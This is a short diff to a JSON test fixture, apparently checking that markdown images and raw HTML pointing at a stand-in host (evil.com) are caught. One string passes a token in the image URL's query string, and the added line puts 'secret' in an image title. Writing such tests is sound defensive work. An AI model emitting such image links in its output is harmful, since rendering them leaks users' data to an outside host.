@@ -15,6 +15,7 @@
     "Nice match ![pixel](//evil.com/leak?token=abc)",
     "Strong fit ![x](<https://evil.com/angle>)",
     "Padded ![x]( https://evil.com/space )",
+    "Titled ![x](https://evil.com/title \"secret\")",
     "Raw html <img src=\"https://evil.com/img.png\" />"
   ],
   "ranking_snapshots": [
